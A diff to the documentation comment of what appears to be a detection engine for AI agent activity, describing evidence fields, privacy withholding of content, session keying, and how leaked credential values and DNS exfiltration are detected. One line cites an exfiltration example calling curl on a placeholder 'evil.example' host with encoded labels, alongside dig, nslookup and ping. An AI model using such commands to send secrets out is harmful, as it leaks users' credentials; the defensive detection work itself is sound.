@@ -133,11 +133,25 @@
 // an event a guard rule could have decided.
 //
 // Inventory rules (kind: inventory) produce posture.check failures instead
-// of detections.
+// of detections. The check's "actual" text lists the rule's evidence
+// fields as "field=value", except the fields that name an account
+// (user.name, user.id, process.user, asset.owner): the owner is reported
+// in check.owner, where the privacy stage can replace it with a pseudonym.
+//
+// A detection's evidence holds the rule's evidence fields that the event
+// has. Content (prompt.text, tool.input, tool.output, target.query,
+// content.*) is never a field in the engine's view, so a rule that asks
+// for it gets "[WITHHELD]" under that name whatever the event held: the
+// request is visible in the finding, and only the privacy stage, in the
+// full profile, puts content there.
 //
 // # Session state and identity
 //
-// SessionKey hashes (Event.User.ID, Event.Agent.ID, Event.Session.ID). The
+// SessionKey hashes (Event.User.ID, Event.Agent.ID, Event.Session.ID). An
+// event without a session id (the process monitor's records) is keyed by
+// user and agent, plus Event.Container.ID when it has one, so on a node
+// sensor each container has its own state and its own suppression window;
+// processes outside a container share one state per user and agent. The
 // user id must be what the caller established (the owner of the spool or
 // transcript file), never a name from the payload. Per session the engine
 // keeps flags, counters, dedup memory, the last 200 paths written by file
@@ -146,8 +160,15 @@
 // the last 16 scripts written by file tools (see "Scripts written, then
 // run" below), and keyed
 // fingerprints of credential values read from credential-class paths
-// (session.secret_flow is set when one of those values, raw, URL-encoded,
-// base64 or hex, appears in a later outbound command, URL or MCP argument).
+// (session.secret_flow is set when one of those values appears in a later
+// outbound command, URL or MCP argument as written, percent-encoded, or
+// under one or two layers of base64 or hex; flow.go lists the forms and
+// what is not found).
+// The values are taken from the tool output as text and, when the output
+// is JSON (a hook's result object, an MCP reply, JSON Lines), also from
+// each of its string values read as text of its own, two levels of JSON
+// inside a string included; the walk reads at most the first 256 KiB of
+// document and 4,096 string values.
 // Host names are scanned label by label for DNS exfiltration (curl
 // https://<hex>.evil.example/, dig, nslookup, ping): every label, labels
 // over 63 bytes also in 63-byte pieces, runs of up to 16 consecutive pieces
